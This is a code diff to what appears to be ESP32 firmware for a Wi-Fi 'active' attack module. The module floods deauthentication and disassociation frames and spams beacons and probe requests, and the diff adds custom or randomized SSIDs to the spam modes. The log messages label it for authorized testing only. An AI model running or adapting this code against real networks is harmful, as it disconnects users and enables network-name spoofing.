@@ -9,7 +9,6 @@ static const char *TAG = "active";
 static volatile bool s_run = false;
 static TaskHandle_t s_task;
 
-typedef struct { active_mode_t mode; uint8_t bssid[6]; uint8_t channel; int duration_sec; bool has_bssid; } active_cfg_t;
 static active_cfg_t s_cfg;
 
 static void build_deauth(uint8_t *f, size_t *len, const uint8_t bssid[6], const uint8_t dst[6], uint16_t reason, bool disassoc)
@@ -78,7 +77,7 @@ static void active_task(void *arg)
     uint32_t sent = 0;
     const char *mname = (cfg.mode==ACT_DEAUTH)?"deauth":(cfg.mode==ACT_DISASSOC)?"disassoc":(cfg.mode==ACT_BEACON_SPAM)?"beacon":"probe";
     char bs[18]="-"; if(cfg.has_bssid) bssid_to_str(cfg.bssid,bs,sizeof(bs));
-    app_log("active: start mode=%s ch=%u target=%s dur=%ds (authorized only)", mname, cfg.channel, bs, cfg.duration_sec);
+    app_log("active: start mode=%s ch=%u target=%s dur=%ds ssid='%s' rand=%d (authorized only)", mname, cfg.channel, bs, cfg.duration_sec, cfg.ssid, cfg.random_ssid);
     ESP_LOGW(TAG, "ACTIVE start mode=%d ch=%u duration=%ds (authorized testing only)", cfg.mode, cfg.channel, cfg.duration_sec);
 
     while (s_run) {
@@ -90,14 +89,26 @@ static void active_task(void *arg)
             for (int i=0;i<10 && s_run;i++) { send_frame(frame, flen); sent++; vTaskDelay(pdMS_TO_TICKS(10)); }
             vTaskDelay(pdMS_TO_TICKS(100));
         } else if (cfg.mode == ACT_BEACON_SPAM) {
-            char ssid[20];
-            snprintf(ssid, sizeof(ssid), "ghost-%04x", (unsigned)(esp_random() & 0xffff));
+            char ssid[33];
+            if (cfg.ssid[0] && !cfg.random_ssid) {
+                strncpy(ssid, cfg.ssid, sizeof(ssid)-1); ssid[sizeof(ssid)-1]=0;
+            } else if (cfg.ssid[0] && cfg.random_ssid) {
+                snprintf(ssid, sizeof(ssid), "%.*s-%04x", 26, cfg.ssid, (unsigned)(esp_random() & 0xffff));
+            } else {
+                snprintf(ssid, sizeof(ssid), "ghost-%04x", (unsigned)(esp_random() & 0xffff));
+            }
             uint8_t frame[128]; size_t flen; build_beacon(frame, &flen, ssid, cfg.channel);
             send_frame(frame, flen); sent++;
             vTaskDelay(pdMS_TO_TICKS(50));
         } else if (cfg.mode == ACT_PROBE_SPAM) {
-            char ssid[20];
-            snprintf(ssid, sizeof(ssid), "probe-%04x", (unsigned)(esp_random() & 0xffff));
+            char ssid[33];
+            if (cfg.ssid[0] && !cfg.random_ssid) {
+                strncpy(ssid, cfg.ssid, sizeof(ssid)-1); ssid[sizeof(ssid)-1]=0;
+            } else if (cfg.ssid[0] && cfg.random_ssid) {
+                snprintf(ssid, sizeof(ssid), "%.*s-%04x", 26, cfg.ssid, (unsigned)(esp_random() & 0xffff));
+            } else {
+                snprintf(ssid, sizeof(ssid), "probe-%04x", (unsigned)(esp_random() & 0xffff));
+            }
             uint8_t frame[96]; size_t flen; build_probe_req(frame, &flen, ssid);
             send_frame(frame, flen); sent++;
             vTaskDelay(pdMS_TO_TICKS(30));
@@ -112,18 +123,25 @@ static void active_task(void *arg)
     vTaskDelete(NULL);
 }
 
-esp_err_t active_start(active_mode_t mode, const uint8_t bssid[6], uint8_t channel, int duration_sec)
+esp_err_t active_start_cfg(const active_cfg_t *cfg)
 {
     if (s_run) return ESP_ERR_INVALID_STATE;
-    s_cfg.mode = mode;
-    s_cfg.channel = channel;
-    s_cfg.duration_sec = duration_sec;
-    s_cfg.has_bssid = false;
-    if (bssid) { memcpy(s_cfg.bssid, bssid, 6); s_cfg.has_bssid = true; }
+    s_cfg = *cfg;
     s_run = true;
     app_state_get()->active = true;
     app_state_get()->mode = MODE_ACTIVE;
     return xTaskCreate(active_task, "active", 4096, NULL, 5, &s_task) == pdPASS ? ESP_OK : ESP_FAIL;
+}
+
+esp_err_t active_start(active_mode_t mode, const uint8_t bssid[6], uint8_t channel, int duration_sec)
+{
+    active_cfg_t cfg = {0};
+    cfg.mode = mode;
+    cfg.channel = channel;
+    cfg.duration_sec = duration_sec;
+    cfg.random_ssid = true;
+    if (bssid) { memcpy(cfg.bssid, bssid, 6); cfg.has_bssid = true; }
+    return active_start_cfg(&cfg);
 }
 
 esp_err_t active_stop(void)
